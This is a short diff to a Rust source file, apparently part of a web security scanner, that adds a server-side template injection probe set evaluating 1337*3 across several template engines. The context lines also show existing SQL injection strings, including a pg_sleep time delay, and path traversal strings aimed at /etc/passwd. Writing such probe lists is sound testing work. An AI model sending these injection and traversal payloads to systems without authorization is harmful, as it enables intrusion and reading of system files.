@@ -44,6 +44,7 @@ fn builtin_payloads(set: &str) -> anyhow::Result<Vec<String>> {
         "xss" => XSS,
         "ssrf" => SSRF,
         "nosql" => NOSQL,
+        "ssti" => SSTI,
         _ => anyhow::bail!("unknown payload set '{set}'"),
     };
     Ok(values.iter().map(|s| s.to_string()).collect())
@@ -60,6 +61,9 @@ const SQLI: &[&str] = &[
     "1); SELECT pg_sleep(3)--",
     "' UNION SELECT NULL-- -",
 ];
+/// 1337*3 in each engine's syntax: match `4011`, which an echo never contains.
+const SSTI: &[&str] = &["{{1337*3}}", "${1337*3}", "<%= 1337*3 %>", "#{1337*3}"];
+
 const TRAVERSAL: &[&str] = &[
     "../../../../etc/passwd",
     "..%2f..%2f..%2fetc%2fpasswd",
